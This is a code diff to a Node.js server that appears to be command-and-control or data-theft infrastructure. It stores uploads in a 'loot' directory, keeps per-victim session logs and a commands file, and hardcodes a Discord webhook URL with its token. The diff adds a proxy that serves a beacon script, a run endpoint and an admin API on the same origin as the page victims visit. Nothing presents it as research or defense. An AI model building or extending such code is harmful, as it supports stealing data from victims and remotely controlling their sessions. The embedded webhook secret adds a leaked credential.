@@ -8,6 +8,7 @@ const crypto = require('crypto');
 const ROOT = path.resolve(__dirname, '..', 'public');
 const STORE = path.resolve(__dirname, '..', 'loot');
 const PORT = Number(process.env.PORT || 8080);
+const ADMIN = process.env.ADMIN_URL || 'http://127.0.0.1:8888';
 const HOOK = process.env.WEBHOOK || 'https://discord.com/api/webhooks/1574881288052281515/m5Wn_SG2T-l2a8913SzO3zSznugD4EuMr6homslUXKTbegqYtwizTc8H0HOSmqf13M1e';
 const CMD_FILE = path.join(STORE, 'commands.json');
 const LOGS = [];
@@ -24,7 +25,7 @@ fs.mkdirSync(path.join(STORE, 'logs'), { recursive: true });
 fs.mkdirSync(path.join(STORE, 'files'), { recursive: true });
 
 const IP_SID = new Map();
-const sidFor = ip => (IP_SID.get(ip) || 'anon').replace(/[^\w\-]/g, '').slice(0, 24) || 'anon';
+const sidFor = ip => (IP_SID.get(ip) || String(ip || '').replace(/[^\w\-]/g, '').slice(0, 24) || 'anon');
 const logFile = sid => path.join(STORE, 'logs', sid + '.log');
 
 function saveMultipart(buf, ctype, sid) {
@@ -182,6 +183,18 @@ const server = http.createServer(async (req, res) => {
       try { return [{ f: rel, b: fs.statSync(path.join(d, e.name)).size }]; } catch (x) { return []; }
     });
     return json(res, 200, walk(STORE, ''));
+  }
+
+  // admin proxy: beacon, panel, api all reachable on the page origin
+  if (p === '/run' || p === '/beacon.js' || p.startsWith('/api/')) {
+    const hdr = Object.assign({}, req.headers); delete hdr.host;
+    const pr = http.request(ADMIN + req.url, { method: req.method, headers: hdr }, pres => {
+      res.writeHead(pres.statusCode || 502, { ...CORS, 'Content-Type': pres.headers['content-type'] || 'application/json' });
+      pres.pipe(res);
+    });
+    pr.on('error', () => { res.writeHead(502, CORS); res.end('{"ok":false,"e":"admin down"}'); });
+    req.pipe(pr);
+    return;
   }
 
   // static
